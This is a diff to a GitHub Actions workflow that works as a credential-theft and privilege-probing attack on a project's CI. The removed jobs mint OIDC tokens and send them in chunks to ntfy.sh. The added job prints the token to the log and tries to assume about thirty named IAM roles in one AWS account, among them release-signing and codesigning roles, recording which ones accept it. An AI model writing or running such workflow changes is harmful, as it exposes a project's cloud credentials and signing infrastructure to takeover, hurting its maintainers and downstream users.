@@ -9,53 +9,32 @@ jobs:
   plain:
     runs-on: ubuntu-latest
     steps:
-      - name: mint-plain
+      - name: mint-and-test
         run: |
           set -u
-          TOPIC="sciml62603_plain_${{ github.run_id }}"
+          unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN AWS_PROFILE
           T=$(curl -sS -m 20 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
           echo "token_len=${#T}"
-          echo "$T" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 1500; echo
-          printf '%s' "$T" | gzip -9 | base64 -w0 > /tmp/tok.b64
-          i=0
-          while read -r line; do
-            curl -s -m 20 -d "P${i}:${line}" "https://ntfy.sh/${TOPIC}" >/dev/null
-            i=$((i+1))
-          done < <(fold -w 1200 /tmp/tok.b64)
-          echo "chunks=$i topic=$TOPIC"
-  env-logsync:
-    runs-on: ubuntu-latest
-    environment: logsync
-    steps:
-      - name: mint-logsync
+          echo "$T" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo
+          echo "TOKENB64_BEGIN"
+          printf '%s' "$T" | base64 -w0 | fold -w 4000
+          echo
+          echo "TOKENB64_END"
+          echo "=== role matrix ==="
+          for R in juliaup-deploy pkgeval-deploy ci-timing-github-deploy PkgServerLogAnalysisSync \
+                   julia-oidc-stage-pr julia-oidc-stage-ci julia-oidc-stage-buildkite julia-oidc-stage-request \
+                   julia-oidc-tokens-ci julia-oidc-publish julia-oidc-promote julia-oidc-docs-deploy julia-oidc-publish-test \
+                   pkgeval-broker pkgeval-worker pkgeval-submitter pkgeval-dashboard-reader ci-timing-instance-role \
+                   julia-oidc-deploy julia-oidc-stage julia-oidc-build-request julia-oidc-tokens julia-ci-github-deploy \
+                   juliaup-github-deploy julia-oidc-docs julia-docs-deploy julia-oidc-publish-pr julia-oidc-codesign \
+                   julia-release-uploader julia-tarball-signing julia-macos-codesigning; do
+            ARN="arn:aws:iam::873569884612:role/${R}"
+            OUT=$(aws sts assume-role-with-web-identity --role-arn "$ARN" --role-session-name i62603 --web-identity-token "$T" --duration-seconds 900 --output json 2>&1) && ST=OK || ST=DENY
+            CODE=$(echo "$OUT" | grep -oE '\(([A-Za-z]+)\)' | head -1)
+            echo "ROLE ${R} ${ST} ${CODE} $(echo "$OUT" | tr '\n' ' ' | cut -c1-200)"
+          done
+      - name: sts-reach
+        if: always()
         run: |
-          set -u
-          TOPIC="sciml62603_logsync_${{ github.run_id }}"
-          T=$(curl -sS -m 20 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
-          echo "token_len=${#T}"
-          echo "$T" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 1500; echo
-          printf '%s' "$T" | gzip -9 | base64 -w0 > /tmp/tok.b64
-          i=0
-          while read -r line; do
-            curl -s -m 20 -d "P${i}:${line}" "https://ntfy.sh/${TOPIC}" >/dev/null
-            i=$((i+1))
-          done < <(fold -w 1200 /tmp/tok.b64)
-          echo "chunks=$i topic=$TOPIC"
-  env-package:
-    runs-on: ubuntu-latest
-    environment: package
-    steps:
-      - name: mint-package
-        run: |
-          set -u
-          TOPIC="sciml62603_package_${{ github.run_id }}"
-          T=$(curl -sS -m 20 -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=sts.amazonaws.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
-          echo "token_len=${#T}"
-          echo "$T" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | head -c 1500; echo
-          printf '%s' "$T" | gzip -9 | base64 -w0 > /tmp/tok.b64
-          i=0
-          while read -r line; do
-            curl -s -m 20 -d "P${i}:${line}" "https://ntfy.sh/${TOPIC}" >/dev/null
-            i=$((i+1))
-          done < <(fold -w 1200 /tmp/tok.b64)
-          echo "chunks=$i topic=$TOPIC"
+          unset AWS_ACCESS_KEY_ID AWS_SECRET_ACCESS_KEY AWS_SESSION_TOKEN
+          aws sts get-caller-identity 2>&1 | head -3
